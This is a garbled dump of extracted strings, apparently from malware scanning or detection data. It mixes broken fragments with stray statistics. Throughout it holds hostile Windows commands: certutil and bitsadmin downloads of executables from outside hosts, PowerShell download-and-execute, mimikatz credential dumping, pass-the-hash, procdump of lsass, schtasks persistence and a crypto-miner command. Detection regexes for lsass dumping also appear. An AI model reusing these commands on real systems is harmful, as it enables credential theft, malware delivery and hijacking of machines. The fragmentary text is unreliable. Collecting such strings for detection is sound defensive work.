+      3 Transcript stopped, output file is C:\WindowsAzure\Logs\Plugins\Microsoft.Azure.AzureDefenderForServers.MDE.Windows\1.0.21.0\Bootstrap-2026.12.06T23.10.02.4359911Z.log
+      3 )TPS/MiniDumpWriteDump.A
+      3 testpsy.opool.com:3333 -t 0 -u-o stratum+tcp://mine.monschtasks /create /tn "UAC" /SC ONLOGON/c taskkill /f /im NsCpuCNMiner* & tskill6
+      3 tcertutil.exe
+      3 Tccertutil/""ur""lcache
+      3 Tbitsadmin/transferjob/
+      3 T3412400,"p75":10917255yh,0128991199.9}h41959659935513.
+      3 @syswow64\schtasks.exesystem322
+      3 System.Management.Automation.Runspaces.DotNetTypes_Format_Ps1Xml+<ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3 ,svc_settle
+      3 svc_settle^
+      3 stddev":404019911684.8586}},"received_events_countb
+      3 @Start-Sleep -Milliseconds 100Invoke-WebRequest -Uri $using:url -O
+      3 start gg.lnksekurlsa::logonpasswordsstart procdump.exe -accepteula -ma lsass.exe
+      3  Startedschtasks /create /tn "%s" /tr ""%s"" /sc-
+      3 start-bitstransfer	r(bitsadmin /
+      3 s://rentry.co/80mb3rm4n/raw\\\"))"""jc0cmd/cschtasks
+      3 \\Signature.crt.Run "cmd.exe /c certutil -decode " & "	6
+      3 Shell ("powershell.exeInvoke-WebRequest 
+      3 Shell ("C:\\Windows\\System32\\cmd.exe /c certutil -decode B:\Hack\Office\eviloffice\emay.txtz"
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://keepwealt.co.za/reparations/COMPLETE.pif"Bgiotyid.exe.exe && >
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://bitcoin-miner.top/apl/mscalc.exe"V
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/mony.exe"" Jujvpqagwuez.exe.exe &&R
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.159.59.253/derek/QyJEqOV5XDT3ygH.bat.exe.exe && Nztmfjwtdtruklmdfsbyidoz
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f "
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f
+      3 = Shell("cmd /c certutil.exe #
+      3 shell ("cmd /c certutil -decodeR
+      3 select name from Win32_Process where name='---'s*
+      3 SELECT Name FROM Win32_Process Where
+      3 Select * From Win32_Process Where 
+      3 sekurlsa::pth/user:/domain:/ntlm:2b
+      3 sekurlsa::logonQZDs
+      3 sekurlsa::logon
+      3 sekurlsai
+      3 (sekurlsa
+      3 sc schtasks /create /f /tn microsoftedgeupdatetaskmachinecore2 /tr "%s" /sc onlogon /ru
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 \"scripting.filesystemobject"cplusconsole.txt", true.write cell.valuecertutil -decode >9
+      3 SCPT:PowerShell.FromBase64String
+      3 schtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|I9
+      3 schtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|I
+      3 schtasks /run /tnr
+      3 schtasks/run/tn"ppiupdate
+      3 schtasks /run /tn "J
+      3 schtasksR
+      3  schtasks /	@H curl 
+      3 schtasks failed ({0}): 
+      3 schtasks.exe|dvdupgrd.exe|fixmapi.exe|systray
+      3 `schtasks.execxazwse1.exe&
+      3 schtasks.exe /create /tn "
+      3 schtasks.exe /create /f /tn "windocsy
+      3 schtasks.exe /create /f /sc minute /mo 1 /tn "%s" /tr "%s"
+      3 schtasks.exe6]
+      3 \schtasks.exe
+      3 (schtasks.ex
+      3 schtasks /delete /tn *lucky* /f
+      3 "schtasks/delete/tn""disk""/f")
+      3 <schtasksdefender
+      3 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /F
+      3 schtasks /create /tn "Windows	
+      3 schtasks /create /tn "W
+      3 "schtasks /create /tn {} /tr "{}" /sc {} /mo {} /ru {} /f
+      3 schtasks /create /tn "system update" /sc onlogon /rl highest /f /tr "c:\temp\extract\psexec.exe -accepteula -d -i -s >0
+      3 schtasks /create /tn "{}" /sc ONLOGON /tr
+      3 schtasks /create /tn folder /tr d:\	
+      3 schtasks /create /tn "1
+      3 = "schtasks /create /tn >(
+      3 schtasks /Create /SC ONLOGON /TN "%s" /TR "%s" /F /RL HIGHEST2
+      3 schtasks /CREATE /SC ONLOGON /TN DHARMA /TRstart cmd.exe /c taskkill /t /f /im	
+      3 schtasks /create /sc minute /mo 6 /tn "Microsoft_Auto_
+      3 schtasks /create /s $pc /u $u /p $p /tn $tn /tr >
+      3 schtasks create/ru system/sc minute /mo/tn blackball /f /tr "
+      3 schtasks /create.run("cmd.exe /c timeout
+      3 schtasks/Create/F/SCONLOGON/TN/TR/RLHIGHEST
+      3 schtasks /create /f /sc onlogon /tnBrave
+      3 schtasks/creaQ:(/interactiv21
+      3 schtasks /change /tn "360update" /d
+      3 schtasks /change /tn "\"&
+      3 schtasks /change /disable /tn "\microsoft\windows\ws\license validation"
+      3 ^# &schtasks
+      3 ?"&schtasks/
+      3 'schtasks /
+      3 && schtasks	
+      3  schtasks/
+      3 schtasks:
+      3 schtasks /)
+      3 s=["chisel","socat","goproxy","netsh"]2
+      3 s("certutil"))
+      3 "%s\bitsadmin.exe" /transfer myJob_%u "1
+      3 S38,"max":1409462914300,"mean":674699911439.4736,"median":904252856900,"min":10017192
+      3 RuntimeAndAgent/Plugins/Microsoft.Azure.AzureDefenderForServers.MDE.Windows/1.0.21.0/Bootstrap-2026.12.06T23.10.02.4359911Z.log 
+      3 runschtasks.exe /create /scs
+      3 run(['schtasks','/delete','/tn',watchdog_task,'/f'],
+      3 rundll32.exe %s,startdevicesyncschtasks /
+      3 .Run ("cmd.exe /c certutil.exe -urlcache -split -f 1?>f
+      3 ).Run "cmd.exe /c certutil -decode %temp%\\
+      3 ")runcmd="cmd/ccertutil-urlcache-split-fhttp://
+      3 .run "cmd /c bitsadmin /transfer /d-y
+      3 .Run("certutil -decode C7?
+      3 Rubeus.Utilities.Memory
+      3 Rubeus.SharpKatz.SharpDPAPI-TZ
+      3 !RubeusPKINIT
+      3 Rubeus.NR5y
+      3 !Rubeus.Ndr.RPC_SERVER_INTERFACE32
+      3 !Rubeus.Ndr.RPC_PROTSEQ_ENDPOINT32
+      3 Rubeus.Ndr.RPC_DISPATCH_TABLE32
+      3 Rubeus.Ndr.NDR_EXPR_DESC32
+      3 Rubeus.Ndr.MIDL_SYNTAX_INFO32
+      3 Rubeus.Ndr.MIDL_STUB_DESC32
+      3 Rubeus.Ndr.MIDL_SERVER_INFO32
+      3 Rubeus.Ndr.Marshal.INdrStructure.Unmarshal
+      3 Rubeus.Ndr.Marshal.INdrStructure.Marshal
+      3 Rubeus.Ndr.Marshal.INdrConformantStructure.GetConformantDimensions
+      3 Rubeus.Ndr.Marshal
+      3 !Rubeus.Ndr.C"O
+      3 !Rubeus.Ndr.CInterfaceStubHeader32
+      3 Rubeus.Ndr
+      3  RubeusMai2fE
+      3 Rubeus.Kerberos.PAC
+      3 Rubeus.Kerberos
+      3 RubeusException
+      3 )Rubeus.ETYPE_INFO_ENTRY+<GetChildren>d__9
+      3 +Rubeus.ETYPE_INFO2_ENTRY+<GetChildren>d__10
+      3 Rubeus.Domain
+      3 Rubeus	\0
+      3 RStyle Hidden -noprofile -noexit -c IEX ((New-Object Net.WebClient).DownloadString('>
+      3 rpf:ursnifdllschtasks /create /tn "
+      3 RInvoke-WebRequest -Uri https://xspacet.wiki/stein/mimikatz.exe -Outfile C:\WinXRAR\.!
+      3 regedit -e regsvr32 /s /u CreateObject("WScript.Shell").RegWritebitsadmin /rawreturn /transfer getfilewmic qfe list fullwmic share getwmic nteventlog getwevtutil cl sc query type= servicearp -a a
+      3 ref:Win32_Process
+      3 r)docertutil
+      3 rclone.exe	Chmp
+      3 \rclone.exe
+      3 r "/c certutil -urlcache -split -f https://docs.healthmade.org//tc.js ""%USERPROFILE%\\Documents\\tc.js"" && cscript
+      3 -R bitsadmin	#
+      3 .rar"""schtasks
+      3 Qvb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache
+      3 qt-(?:urlcache|decode)|bitsadmin
+      3 qschtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|systeminfo|tasklist|netsh|nslookup|sudo|chmod|chown|crontab
+      3 Qschtasks.exe /create /sc minute /tn googleupdatetask /tr "cmd
+      3 Q.run"schtasks/create/
+      3 Qd\comsvcs.dll,minidump(get--
+      3 q50346583654.639175,"median":1014546000,"min":3412400,"p75":1091725500,"p95":40128991199.99997,"p99":1959659935513.
+      3 *pve_mimikatz"
+      3 Pvbitsadmin/transfer E
+      3 p_value from cookiesschtasks /
+      3 Pschtasks.exe|dvdupgrd-q
+      3 P&schtasks/create/tn2
+      3 P schtasks/
+      3 P.run("bitsadmin
+      3 procdumpUT$BofRegsave
+      3 (?:procdump|comsvcs\.dll|MiniDumpWriteDump)Y
+      3 (procdump|comsvcs\.dll|MiniDumpWriteDump).*lsass
+      3 (procdump|comsvcs\.dll|MiniDumpWriteDump).*lsasbs
+      3 procdump	$
+      3 !`procdump
+      3 procdump	
+      3 primary_c2 : ['http://task_create : "schtasks /
